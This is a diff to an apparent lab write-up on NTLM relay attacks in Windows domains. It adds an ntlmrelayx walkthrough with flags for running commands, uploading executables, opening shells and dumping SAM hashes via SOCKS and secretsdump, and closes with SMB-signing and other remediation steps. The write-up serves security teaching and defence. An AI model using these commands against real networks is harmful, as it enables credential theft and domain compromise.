@@ -259,6 +259,8 @@ The best part is he doesn't even need to authenticate, back on our Responder we 
 
 Any authed user can add (not overwrite) a DNS node, so we add a * wildcard --> every name that doesn't already exist resolves to us, through real DNS.
 
+<img width="1937" height="1625" alt="adidns-flow" src="https://github.com/user-attachments/assets/3eb0fb7a-6e24-4d61-94b8-e9066ed62f5a" />
+
 **1/ First We add the Wildcard record :**
 
 ```bash
@@ -299,7 +301,7 @@ From there we wait , say someone tried to access something and somehow mistyped 
 
 <img width="754" height="304" alt="image" src="https://github.com/user-attachments/assets/246ab939-7159-4821-ae92-9aa96716eb88" />
 
-All he needs to do is type the path — the moment Explorer tries to autocomplete the shares , it opens an SMB connection and we catch the NTLMv2 , no Enter needed :)
+All he needs to do is type the path the moment Explorer tries to autocomplete the shares , it opens an SMB connection and we catch the NTLMv2 , no Enter needed :)
 
 <img width="1361" height="569" alt="image" src="https://github.com/user-attachments/assets/f7b0956e-e298-45db-93b3-b5d33d822ac7" />
 
@@ -329,6 +331,8 @@ That's the gap mitm6 abuses. We answer those DHCPv6 requests, and when we do, we
 And since Windows prefers **IPv6**, the victim now sends its DNS queries to us. 
 
 From there we selectively answer, the big prize being WPAD : every Windows box auto-hunts for a proxy config, so we answer that lookup, feed it a wpad.dat that says **"route all your web traffic through me,"** and the moment it makes any HTTP request, its NTLM auth comes flying to us, which we relay onward. No LLMNR, no broadcast, no typos needed, it just works because IPv6 was sitting there enabled and ignored.
+
+<img width="1937" height="1625" alt="mitm6-flow" src="https://github.com/user-attachments/assets/6db412a8-973f-42b4-9d34-c6f450abee91" />
 
 **1/ Frist we start our mitm6 (Our Rogue DHCP Server) :**
 
@@ -401,5 +405,146 @@ If we check ntlmrelayx we see that we got admin rights this time :
 
 That's how we abuse IPV6 to coerce .
 
+Now let's move into the impacket-ntlmrelayx tool : 
 
 
+## Impacket-ntlmrelayx deep dive : 
+
+ntlmrelayx is the relay engine. Responder/mitm6/ADIDNS get the victim to authenticate to you; ntlmrelayx is what takes that authentication and replays it to a target. It stands up listeners (SMB, HTTP, WCF, RAW) on your box, waits for an inbound auth, and forwards it.
+
+
+### Picking the target : 
+
+```bash
+# one target
+impacket-ntlmrelayx -t smb://10.10.10.20 -smb2support
+
+# a list (one target per line, same scheme syntax)
+impacket-ntlmrelayx -tf targets.txt -smb2support
+```
+
+The scheme in front of the target decides the protocol you relay into, and it does not have to match how the auth came in (that's the whole cross-protocol game):
+
+
+- **-tf targets.txt + -w** --> watch the file and pick up new targets you add on the fly.
+- **-smb2support** --> always include it, SMB2/3 negotiation.
+- If no scheme is given it assumes **smb://.**
+
+
+### The Listeners :
+
+By default it serves SMB and HTTP (and WCF/RAW). When you're also running Responder, you'll clash on port 445/80, so turn off the servers you don't need:
+
+```bash
+--no-http-server      # drop the HTTP listener
+--no-smb-server       # drop the SMB listener
+--no-wcf-server
+--no-raw-server
+--smb-port 445        # change ports if needed
+--http-port 80
+-ip 10.10.10.1        # bind the listeners to a specific interface
+-6                    # listen on IPv6 (pair this with mitm6)
+```
+
+*Keep in mind*: **Responder** owns poisoning, **ntlmrelayx** owns the relay. If you let Responder answer SMB and ntlmrelayx also bind 445, they won't work together. Either Responder captures or ntlmrelayx relays, not both on the same port.
+
+
+### What happens on a successful SMB relay? 
+
+If the relayed account is local admin on the target, the default action dumps the SAM. You can change what it does:
+
+```bash
+-c 'whoami'                 # run a custom command on the target
+-e /path/payload.exe        # upload and run an executable
+-i                          # interactive SMB shell (connect to 127.0.0.1:11000+)
+--no-dump                   # don't auto-dump the SAM
+--enum-local-admins         # list local admins on the target
+-l loot/                    # where loot gets written
+```
+
+So the minimal "relay and dump" we ran in the lab:
+
+```bash
+impacket-ntlmrelayx -t smb://10.10.10.20 -smb2support
+``` 
+
+The victim authenticates --> if admin on .20 --> SAM hashes land in the console
+
+
+### SOCKS : the one to actually remember : 
+
+Instead of firing a single action the moment auth lands, -socks keeps every relayed session alive and exposes them through a SOCKS proxy. You browse the sessions later with your own tools, no need to catch the timing.
+
+```bash
+impacket-ntlmrelayx -tf targets.txt -smb2support -socks
+```
+
+Once we get a successful login : 
+
+<img width="1631" height="296" alt="image" src="https://github.com/user-attachments/assets/a53e6c54-7d9d-458d-8b36-0f97ddfb6dbd" />
+
+We see that we have Status Admin True, now from here we just use proxychains to execute commands as the user we're relaying, in this case let's dump the SAM : 
+
+```bash
+proxychains impacket-secretsdump -no-pass 2SEC/Administrateur@10.10.10.60
+```
+
+<img width="1627" height="714" alt="image" src="https://github.com/user-attachments/assets/eee244d5-05d5-43fa-8947-924244668290" />
+
+
+### Where it goes next? 
+
+Everything above relays **SMB** into **SMB**. But the scheme up front can be **ldap://**, **http://** or **mssql://** instead, and that's where it stops being **"dump a SAM"** and starts being **"own the domain"** : **DCSync** rights over **LDAP**, a certificate over **ADCS web enrollment (ESC8)**, **RBCD**, and much more. 
+
+But that's its own post. For now, SMB to SMB is enough for this one . 
+
+<img width="1937" height="1281" alt="relay-schemes" src="https://github.com/user-attachments/assets/2bf9603c-ddd9-4bb5-94f2-17df44ce74f6" />
+
+## Remediation : 
+
+For the remediation , the most straight forward step is to enable SMB signing on the machines, since the whole post stands on `signing:False` Flip it and the relay is gone.
+
+Either we can do it from the GPO (the domain GPO , since domain GPO will always override the local policy), the domain GPO lives in the DC (AD + SYSVOL) : 
+
+On DC01, open gpmc.msc (Group Policy Management Console).
+
+Either edit an existing GPO or right-click the domain/OU --> Create a GPO here and link it, then Edit it and set the signing options under :
+
+<img width="991" height="585" alt="image" src="https://github.com/user-attachments/assets/d2e16fd4-57fc-48c4-bda8-ea0554e5c70e" />
+
+Once created, right click on it and then modify it : 
+
+```text
+Configuration ordinateur
+    └─ Stratégies
+       └─ Paramètres Windows
+          └─ Paramètres de sécurité
+             └─ Stratégies locales
+                └─ Options de sécurité
+```
+
+ <img width="1022" height="583" alt="image" src="https://github.com/user-attachments/assets/a45bf0d8-c379-4921-becc-9ad801fc3ba2" />
+
+Then we look for the one that signs all traffic always : 
+
+<img width="1032" height="615" alt="image" src="https://github.com/user-attachments/assets/640c38c3-f8c2-408c-b1c5-9e88dbef4093" />
+
+Then we enable it , from there we update the GPO : 
+
+```powershell
+gpupdate /force
+```
+
+Once we run the `update` on the host , the smb signing will be enforced from now on : 
+
+<img width="2269" height="221" alt="image" src="https://github.com/user-attachments/assets/d574f8f1-83e6-4bad-80bf-41c98693e1f0" />
+
+Of course there are other remediation, in case you had to keep smb signing on : 
+
+- **Disable LLMNR / NBT-NS / mDNS** --> kills the broadcast poisoning (Responder)
+- **Disable WPAD + harden IPv6 (DHCPv6/RA guard, or block IPv6 if unused)** --> kills mitm6
+- **ADIDNS** --> can't fully disable (authed users can add records), so monitor for wildcard records + alert on it
+- **Tiering / don't let Domain Admins log into workstations** --> even a successful relay grabs nothing juicy
+- **Push toward Kerberos / disable NTLM where you can** --> the long game
+
+But we'll go into details about them in other blogs since for this one the main one is just to enforce the smb signing . 
